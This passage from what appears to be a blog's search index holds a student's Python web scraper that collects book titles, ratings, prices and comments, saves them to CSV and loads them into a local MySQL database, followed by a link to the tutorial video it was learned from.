= req_detailxpath.xpath(<span class="string">&#x27;//img[@rel=&quot;v:photo&quot;]/@src&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                info_text = <span class="string">&#x27;&#x27;</span>.join(req_detailxpath.xpath(<span class="string">&#x27;//div[@id=&quot;info&quot;]/text()&#x27;</span>))</span><br><span class="line">                year_match = re.search(<span class="string">r&#x27;(\d&#123;4&#125;-\d&#123;1,2&#125;)&#x27;</span>, info_text)</span><br><span class="line">                year = year_match.group(<span class="number">1</span>) <span class="keyword">if</span> year_match <span class="keyword">else</span> <span class="string">&quot;未知年份&quot;</span></span><br><span class="line"></span><br><span class="line">                <span class="comment"># 安全获取价格 - 更健壮的正则表达式</span></span><br><span class="line">                price_match = re.search(<span class="string">r&#x27;(\d+)\.\d+元?&#x27;</span>, info_text)</span><br><span class="line">                price = price_match.group(<span class="number">1</span>) <span class="keyword">if</span> price_match <span class="keyword">else</span> <span class="string">&quot;0&quot;</span></span><br><span class="line">                <span class="comment"># 评分</span></span><br><span class="line">                rate_match = req_detailxpath.xpath(<span class="string">&#x27;//strong[@property=&quot;v:average&quot;]/text()&#x27;</span>)[<span class="number">0</span>].strip()</span><br><span class="line">                rate = rate_match <span class="keyword">if</span> rate_match <span class="keyword">else</span> <span class="string">&quot;无&quot;</span></span><br><span class="line">                comment = []</span><br><span class="line">                <span class="keyword">for</span> path <span class="keyword">in</span> req_detailxpath.xpath(<span class="string">&#x27;//ul/li[@class=&quot;comment-item&quot;]&#x27;</span>):</span><br><span class="line">                    comment_content = path.xpath(<span class="string">&#x27;.//p[@class=&quot;comment-content&quot;]/span[1]/text()&#x27;</span>)</span><br><span class="line">                    <span class="comment"># // 表示任意深度的后代节点</span></span><br><span class="line">                    comment_time = path.xpath(<span class="string">&#x27;.//span[@class=&quot;comment-info&quot;]//a[@class=&quot;comment-time&quot;]/text()&#x27;</span>)</span><br><span class="line"></span><br><span class="line">                    comment.append(&#123;</span><br><span class="line">                        <span class="string">&quot;comment_time&quot;</span>: comment_time,</span><br><span class="line">                        <span class="string">&quot;comment_content&quot;</span>: comment_content</span><br><span class="line">                    &#125;)</span><br><span class="line">                comment = json.dumps(comment)</span><br><span class="line">                <span class="variable language_">self</span>.write_to_csv([tag,title, author, year, cover, rate, price, comment])</span><br><span class="line">                <span class="built_in">print</span>( &#123;</span><br><span class="line">                    <span class="string">&#x27;tag&#x27;</span>:tag <span class="keyword">if</span> tag <span class="keyword">else</span> <span class="string">&quot;未知标签&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;title&#x27;</span>: title <span class="keyword">if</span> title <span class="keyword">else</span> <span class="string">&quot;未知题目&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;author&#x27;</span>: author <span class="keyword">if</span> author <span class="keyword">else</span> <span class="string">&quot;未知作者&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;year&#x27;</span>: year <span class="keyword">if</span> year <span class="keyword">else</span> <span class="string">&quot;未知年份&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;cover&#x27;</span>: cover <span class="keyword">if</span> cover <span class="keyword">else</span> <span class="string">&quot;未知封面&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;rate&#x27;</span>: rate <span class="keyword">if</span> rate <span class="keyword">else</span> <span class="string">&quot;未知评分&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;price&#x27;</span>: price <span class="keyword">if</span> price <span class="keyword">else</span> <span class="string">&quot;未知价格&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;comment&#x27;</span>: comment <span class="keyword">if</span> comment <span class="keyword">else</span> <span class="string">&quot;未知评论&quot;</span></span><br><span class="line">                &#125;)</span><br><span class="line">        <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;爬取失败：<span class="subst">&#123;e&#125;</span>&quot;</span>)</span><br><span class="line">            <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># GEI后就存csv,然后存到数据库</span></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">write_to_csv</span>(<span class="params">self,data</span>):</span><br><span class="line">        <span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;./temp.csv&#x27;</span>,<span class="string">&#x27;a&#x27;</span>,newline=<span class="string">&#x27;&#x27;</span>,encoding=<span class="string">&#x27;utf-8&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">            writer=csv.writer(f)</span><br><span class="line">            writer.writerow(data)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">csv_init</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">not</span> os.path.exists(<span class="string">&#x27;./temp.csv&#x27;</span>):</span><br><span class="line">            <span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;./temp.csv&#x27;</span>,<span class="string">&#x27;a&#x27;</span>,newline=<span class="string">&#x27;&#x27;</span>,encoding=<span class="string">&#x27;utf-8&#x27;</span>)<span class="keyword">as</span> f:</span><br><span class="line">                writer=csv.writer(f)</span><br><span class="line">                writer.writerow([<span class="string">&#x27;tag&#x27;</span>,<span class="string">&#x27;title&#x27;</span>,<span class="string">&#x27;author&#x27;</span>,<span class="string">&#x27;year&#x27;</span>,<span class="string">&#x27;cover&#x27;</span>,<span class="string">&#x27;rate&#x27;</span>,<span class="string">&#x27;price&#x27;</span>,<span class="string">&#x27;comment&#x27;</span>])</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">data</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="variable language_">self</span>.conn = pymysql.connect(host=<span class="string">&#x27;127.0.0.1&#x27;</span>, user=<span class="string">&#x27;root&#x27;</span>, passwd=<span class="string">&#x27;1111&#x27;</span>, port=<span class="number">3306</span>, database=<span class="string">&#x27;spider&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">write_to_database</span>(<span class="params">self,csv</span>):</span><br><span class="line">        df = pd.read_csv(csv)</span><br><span class="line">        df = df.where(df.notnull(), <span class="literal">None</span>)</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            <span class="keyword">with</span> <span class="variable language_">self</span>.conn.cursor() <span class="keyword">as</span> cursor:</span><br><span class="line">                insert_sql = <span class="string">&quot;insert into book(tag,title,author,year,cover,rate,price,comment) &quot;</span> \</span><br><span class="line">                             <span class="string">&quot;values (%(tag)s,%(title)s, %(author)s, %(year)s, %(cover)s, %(rate)s, %(price)s, %(comment)s)&quot;</span></span><br><span class="line">                insert_data = []</span><br><span class="line">                <span class="keyword">for</span> _, row <span class="keyword">in</span> df.iterrows():</span><br><span class="line">                    <span class="comment"># if pd.isna(row[&#x27;tag&#x27;]|row[&#x27;title&#x27;]|row[&#x27;author&#x27;]|row[&#x27;year&#x27;]|row[&#x27;cover&#x27;]|row[&#x27;rate&#x27;]|row[&#x27;price&#x27;]|row[&#x27;comment&#x27;]):</span></span><br><span class="line">                        <span class="comment"># 处理缺失值</span></span><br><span class="line">                        <span class="comment"># insert_data.append(None)</span></span><br><span class="line">                    insert_data.append(&#123;</span><br><span class="line">                        <span class="string">&#x27;tag&#x27;</span>: row[<span class="string">&#x27;tag&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;tag&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;title&#x27;</span>: row[<span class="string">&#x27;title&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;title&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;author&#x27;</span>: row[<span class="string">&#x27;author&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;author&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;year&#x27;</span>: row[<span class="string">&#x27;year&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;year&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;cover&#x27;</span>: row[<span class="string">&#x27;cover&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;cover&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;rate&#x27;</span>: row[<span class="string">&#x27;rate&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;rate&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;price&#x27;</span>: row[<span class="string">&#x27;price&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;price&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;comment&#x27;</span>: row[<span class="string">&#x27;comment&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;comment&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span></span><br><span class="line">                    &#125;)</span><br><span class="line"></span><br><span class="line">                batch_size = <span class="number">40</span></span><br><span class="line">                total_rows = <span class="built_in">len</span>(insert_data)</span><br><span class="line"></span><br><span class="line">                <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, total_rows, batch_size):</span><br><span class="line">                    batch = insert_data[i:i + batch_size]</span><br><span class="line">                    cursor.executemany(insert_sql, batch)</span><br><span class="line">                    <span class="variable language_">self</span>.conn.commit()</span><br><span class="line">                <span class="variable language_">self</span>.conn.commit()</span><br><span class="line">        <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;数据库错误：<span class="subst">&#123;e&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__==<span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    newspider=spider(<span class="number">0</span>,<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">    tags = [<span class="string">&#x27;小说&#x27;</span>, <span class="string">&#x27;文学&#x27;</span>]</span><br><span class="line">    page=<span class="number">2</span></span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> tags:</span><br><span class="line">        time.sleep(<span class="number">10</span>)  <span class="comment"># 每爬取一段时间数据休息 30 s， 防止被爬虫系统检测到</span></span><br><span class="line">        <span class="keyword">for</span> j <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>,page+<span class="number">1</span>):</span><br><span class="line">            newspider=spider(j,i)</span><br><span class="line">            newspider.csv_init()</span><br><span class="line">            newspider.get_detail(i)</span><br><span class="line">    db=data()</span><br><span class="line">    db.write_to_database(<span class="string">&#x27;./temp.csv&#x27;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># CREATE TABLE IF NOT EXISTS book (</span></span><br><span class="line"><span class="comment"># b_id  int(10) AUTO_INCREMENT PRIMARY KEY,</span></span><br><span class="line"><span class="comment">#                     tag VARCHAR(20),</span></span><br><span class="line"><span class="comment">#                     title VARCHAR(200),</span></span><br><span class="line"><span class="comment">#                     author VARCHAR(100),</span></span><br><span class="line"><span class="comment">#                     year CHAR(10),</span></span><br><span class="line"><span class="comment">#                     cover VARCHAR(300),</span></span><br><span class="line"><span class="comment">#                     rate FLOAT,</span></span><br><span class="line"><span class="comment">#                     price VARCHAR(20),</span></span><br><span class="line"><span class="comment">#                     comment JSON,</span></span><br><span class="line"><span class="comment">#                     crawl_time TIMESTAMP DEFAULT CURRENT_TIMESTAMP</span></span><br><span class="line"><span class="comment">#                 ) ENGINE=InnoDB DEFAULT CHARSET=utf8mb4</span></span><br><span class="line"><span class="comment"># delete from book;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p>学的b站视频：</p>
-<p><a href="https://www.bilibili.com/video/BV1ta1yYfEis/?buvid=XXE052DEF87809FC60A50A244DE5EFCCF7B29&is_story_h5=false&mid=Dz9tedHPLI0nxRpU5K2V9g==&p=8&plat_id=168&share_from=ugc&share_medium=android&share_plat=android&share_session_id=e230cb0a-a5f4-441c-8c32-d0712aec35c2&share_source=WEIXIN&share_tag=s_i&spmid=main.my-history-search-result.option-more.0&timestamp=1750752022&unique_k=c1vPdbt&up_id=384650805&vd_source=a3d4488494e8456375bd6d1e86850642">https://www.bilibili.com/video/BV1ta1yYfEis/?buvid=XXE052DEF87809FC60A50A244DE5EFCCF7B29&amp;is_story_h5=false&amp;mid=Dz9tedHPLI0nxRpU5K2V9g%3D%3D&amp;p=8&amp;plat_id=168&amp;share_from=ugc&amp;share_medium=android&amp;share_plat=android&amp;share_session_id=e230cb0a-a5f4-441c-8c32-d0712aec35c2&amp;share_source=WEIXIN&amp;share_tag=s_i&amp;spmid=main.my-history-search-result.option-more.0&amp;timestamp=1750752022&amp;unique_k=c1vPdbt&amp;up_id=384650805&amp;vd_source=a3d4488494e8456375bd6d1e86850642</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>爬虫</tag>
       </tags>
   </entry>
 </search>
